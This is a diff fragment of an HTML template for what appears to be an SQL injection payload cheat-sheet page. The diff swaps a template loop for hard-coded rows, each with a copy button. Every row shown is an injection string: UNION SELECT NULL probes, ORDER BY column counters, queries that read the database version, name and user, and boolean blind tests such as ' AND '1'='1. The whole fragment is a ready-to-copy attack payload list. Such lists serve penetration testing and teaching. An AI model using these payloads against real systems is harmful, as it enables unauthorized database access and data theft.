+                                    <span class="badge badge-primary text-xs">Union</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' UNION SELECT NULL,NULL--', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; UNION SELECT NULL,NULL,NULL--</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-primary text-xs">Union</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' UNION SELECT NULL,NULL,NULL--', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; UNION SELECT NULL,NULL,NULL,NULL--</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-primary text-xs">Union</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' UNION SELECT NULL,NULL,NULL,NULL--', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; UNION ALL SELECT NULL--</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-primary text-xs">Union</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' UNION ALL SELECT NULL--', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; UNION ALL SELECT NULL,NULL--</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-primary text-xs">Union</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' UNION ALL SELECT NULL,NULL--', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; ORDER BY 1--</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-primary text-xs">Union</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' ORDER BY 1--', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; ORDER BY 2--</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-primary text-xs">Union</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' ORDER BY 2--', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; ORDER BY 3--</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-primary text-xs">Union</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' ORDER BY 3--', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; ORDER BY 10--</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-primary text-xs">Union</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' ORDER BY 10--', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; UNION SELECT @@version--</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-primary text-xs">Union</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' UNION SELECT @@version--', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; UNION SELECT database()--</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-primary text-xs">Union</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' UNION SELECT database()--', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; UNION SELECT user()--</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-primary text-xs">Union</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' UNION SELECT user()--', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
                         </div>
                     </div>
                     
@@ -448,19 +941,103 @@
                             <span class="collapse-icon text-gray-500">▼</span>
                         </button>
                         <div id="boolean-payloads" class="payload-category-content p-4 space-y-2 bg-white dark:bg-gray-900">
-                            {% for payload in "' AND '1'='1|' AND '1'='2|' AND 'a'='a|' AND 'a'='b|1' AND '1'='1|1' AND '1'='2|') AND ('1'='1|') AND ('1'='2"%}
+                            
                             <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
-                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">{{ payload }}</code>
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; AND &#x27;1&#x27;=&#x27;1</code>
                                 <div class="flex items-center gap-2">
                                     <span class="badge badge-success text-xs">Boolean</span>
                                     <span class="badge badge-secondary text-xs">All DBs</span>
-                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('{{ payload }}', this)"
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' AND \'1\'=\'1', this)"
                                             title="Copy to clipboard">
                                         📋 Copy
                                     </button>
                                 </div>
                             </div>
-                            {% endfor %}
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; AND &#x27;1&#x27;=&#x27;2</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-success text-xs">Boolean</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' AND \'1\'=\'2', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; AND &#x27;a&#x27;=&#x27;a</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-success text-xs">Boolean</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' AND \'a\'=\'a', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27; AND &#x27;a&#x27;=&#x27;b</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-success text-xs">Boolean</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\' AND \'a\'=\'b', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">1&#x27; AND &#x27;1&#x27;=&#x27;1</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-success text-xs">Boolean</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('1\' AND \'1\'=\'1', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">1&#x27; AND &#x27;1&#x27;=&#x27;2</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-success text-xs">Boolean</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('1\' AND \'1\'=\'2', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27;) AND (&#x27;1&#x27;=&#x27;1</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-success text-xs">Boolean</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\') AND (\'1\'=\'1', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
+                            <div class="flex items-center justify-between p-3 bg-gray-50 dark:bg-gray-800 rounded-lg hover:bg-gray-100 dark:hover:bg-gray-700 transition-colors">
+                                <code class="flex-1 text-sm text-gray-800 dark:text-gray-200 font-mono">&#x27;) AND (&#x27;1&#x27;=&#x27;2</code>
+                                <div class="flex items-center gap-2">
+                                    <span class="badge badge-success text-xs">Boolean</span>
+                                    <span class="badge badge-secondary text-xs">All DBs</span>
+                                    <button class="btn btn-sm btn-secondary" onclick="copyToClipboard('\') AND (\'1\'=\'2', this)"
+                                            title="Copy to clipboard">
+                                        📋 Copy
+                                    </button>
+                                </div>
+                            </div>
+                            
                         </div>
                     </div>
                 </div>
